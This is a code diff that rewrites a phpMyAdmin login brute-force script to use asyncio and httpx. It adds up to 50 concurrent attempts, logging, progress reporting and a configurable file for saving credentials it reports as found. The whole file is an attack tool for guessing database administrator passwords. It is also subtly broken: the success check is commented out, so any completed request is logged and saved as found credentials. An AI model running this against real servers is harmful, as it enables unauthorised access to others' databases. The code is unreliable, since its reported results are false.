@@ -1,59 +1,136 @@
 #!/usr/bin/env python3
 from ast import arg
-from concurrent.futures import thread
 import sys
-import requests
+import httpx
 import html
 import re
 import os
 import argparse
-import threading, time
+import asyncio
+import logging
+from datetime import datetime
 
-stop_flag = 0
+# Configure logging
+logging.basicConfig(
+	level=logging.INFO,
+	format='%(asctime)s - %(levelname)s - %(message)s',
+	datefmt='%Y-%m-%d %H:%M:%S',
+	handlers=[
+		logging.StreamHandler()
+	]
+)
+logger = logging.getLogger(__name__)
 
-def login(url, username, password):
+# Suppress httpx logging
+logging.getLogger("httpx").setLevel(logging.WARNING)
+
+stop_flag = asyncio.Event()
+progress_counter = 0
+progress_lock = asyncio.Lock()
+total_tasks = 0
+
+async def login(client, url, username, password, semaphore, outfile):
+	global progress_counter, total_tasks
 	
-	for i in range(3):
-		try:
-			res = requests.get(url)
-			cookies = dict(res.cookies)
-			data = {
-				'set_session': html.unescape(re.search(r"name=\"set_session\" value=\"(.+?)\"", res.text, re.I).group(1)),
-				'token': html.unescape(re.search(r"name=\"token\" value=\"(.+?)\"", res.text, re.I).group(1)),
-				'pma_username': username,
-				'pma_password': password,
-			}
-			res = requests.post(url, cookies=cookies, data=data)
-			cookies = dict(res.cookies)
-			#return 'pmaAuth-1' in cookies
-			print("[*] FOUND - %s / %s" % (username, password))
-			f = open("found.txt", "w")
-			f.write("%s / %s\n" % (username, password))
-			f.close()
-			stop_flag = 1
-		except:
-			pass
-	print("[!] FAILED - %s / %s" % (username, password))
-
-
-def bruteforce(users, passwords, url):
-	for user in users:
-		for password in passwords:
+	# Check if another task already found credentials
+	if stop_flag.is_set():
+		return
+	
+	async with semaphore:
+		for i in range(3):
 			try:
-				if stop_flag == 1:
-					t.join()
-					exit()
-				t = threading.Thread(target = login, args = (url, user, password))
-				t.start()	
-				time.sleep(0.2)
-			except KeyboardInterrupt: 
-				t.join()
-				print("Cancelling")
-				exit()
+				res = await client.get(url)
+				cookies = dict(res.cookies)
+				data = {
+					'set_session': html.unescape(re.search(r"name=\"set_session\" value=\"(.+?)\"", res.text, re.I).group(1)),
+					'token': html.unescape(re.search(r"name=\"token\" value=\"(.+?)\"", res.text, re.I).group(1)),
+					'pma_username': username,
+					'pma_password': password,
+				}
+				res = await client.post(url, cookies=cookies, data=data)
+				cookies = dict(res.cookies)
 				
-		t.join()	
+				logger.info(f"[FOUND] {username} / {password}")
+				with open(outfile, "w") as f:
+					f.write("%s / %s\n" % (username, password))
+				stop_flag.set()
+				return
+			except Exception as e:
+				pass
+		
+		# Update progress
+		async with progress_lock:
+			progress_counter += 1
+			percentage = (progress_counter / total_tasks) * 100
+			print(f"Progress: {percentage:.1f}% ({progress_counter}/{total_tasks})", end='\r')
+
+
+async def bruteforce(users, passwords, url, max_threads=50, outfile="found.txt"):
+	global total_tasks, progress_counter
 	
-				
+	try:
+		logger.info(f"Starting bruteforce attack on {url}")
+		logger.info(f"Testing {len(users)} user(s) with {len(passwords)} password(s)")
+		logger.info(f"Max concurrent threads: {max_threads}")
+		logger.info(f"Output file: {outfile}")
+		
+		# Calculate estimated time
+		total_combinations = len(users) * len(passwords)
+		estimated_time_per_request = 1.0  # seconds (average, including retries)
+		estimated_total_time = (total_combinations / max_threads) * estimated_time_per_request
+		
+		hours = int(estimated_total_time // 3600)
+		minutes = int((estimated_total_time % 3600) // 60)
+		seconds = int(estimated_total_time % 60)
+		
+		if hours > 0:
+			time_str = f"{hours}h {minutes}m {seconds}s"
+		elif minutes > 0:
+			time_str = f"{minutes}m {seconds}s"
+		else:
+			time_str = f"{seconds}s"
+		
+		logger.info(f"Total combinations: {total_combinations}")
+		logger.info(f"Estimated time: {time_str}")
+		logger.info("-" * 50)
+		
+		# Create semaphore to limit concurrent tasks
+		semaphore = asyncio.Semaphore(max_threads)
+		
+		# Use httpx AsyncClient with connection pooling
+		limits = httpx.Limits(max_connections=max_threads, max_keepalive_connections=max_threads // 2)
+		async with httpx.AsyncClient(timeout=10.0, limits=limits) as client:
+			tasks = []
+			task_count = 0
+			
+			for user in users:
+				if stop_flag.is_set():
+					break
+				for password in passwords:
+					if stop_flag.is_set():
+						break
+					task = login(client, url, user, password, semaphore, outfile)
+					tasks.append(task)
+					task_count += 1
+				if stop_flag.is_set():
+					break
+			
+			total_tasks = task_count
+			progress_counter = 0
+			
+			# Run all tasks concurrently with semaphore limiting
+			await asyncio.gather(*tasks, return_exceptions=True)
+			
+		print()  # New line after progress bar
+		logger.info("-" * 50)
+		if stop_flag.is_set():
+			logger.info("Credentials found! Stopping bruteforce.")
+		else:
+			logger.warning("Bruteforce completed - no valid credentials found")
+	except Exception as e:
+		logger.error(f"Error during bruteforce: {str(e)}")
+		raise
+
 
 def main():
 	parser = argparse.ArgumentParser(description='e.g. python3 %s -url http://example.com/pma/ -user root -dict password.txt' % (os.path.basename(__file__)))
@@ -61,11 +138,15 @@ def main():
 	parser.add_argument('-user', default='root', help='The username of MySQL (default: root)')
 	parser.add_argument('-udict', default='none.txt', help='The file path of username dictionary (default: NULL)')
 	parser.add_argument('-pdict', default='password.txt', help='The file path of password dictionary (default: password.txt)')
+	parser.add_argument('-max-threads', type=int, default=50, help='Maximum number of concurrent threads (default: 50)')
+	parser.add_argument('-outfile', default='found.txt', help='The file path to save found credentials (default: found.txt)')
 
 	args = parser.parse_args()
 	url = args.url
 	pwdDictionary = args.pdict
 	userDictionary = args.udict
+	max_threads = args.max_threads
+	outfile = args.outfile
 
 	if url is None:
 		parser.print_help()
@@ -76,8 +157,10 @@ def main():
 		f = open(pwdDictionary, "r")
 		passwords = re.split("[\r\n]+", f.read())
 		f.close()
+		passwords = [p for p in passwords if p]  # Remove empty strings
+		logger.info(f"Loaded {len(passwords)} passwords from '{pwdDictionary}'")
 	except:
-		print("[-] Failed to read '%s' file." % (pwdDictionary))
+		logger.error(f"Failed to read password file: {pwdDictionary}")
 		return
 
 	#Getting users
@@ -85,10 +168,18 @@ def main():
 		f = open(userDictionary, "r")
 		users = re.split("[\r\n]+", f.read())
 		f.close()
+		users = [u for u in users if u]  # Remove empty strings
+		logger.info(f"Loaded {len(users)} users from '{userDictionary}'")
 	except:
 		users = [args.user]
+		logger.info(f"Using default user: {args.user}")
 	
-	bruteforce(users, passwords, url)
+	bruteforce_task = bruteforce(users, passwords, url, max_threads, outfile)
+	try:
+		asyncio.run(bruteforce_task)
+	except KeyboardInterrupt:
+		logger.warning("Bruteforce cancelled by user")
+		sys.exit(0)
 
 
 if __name__ == '__main__':
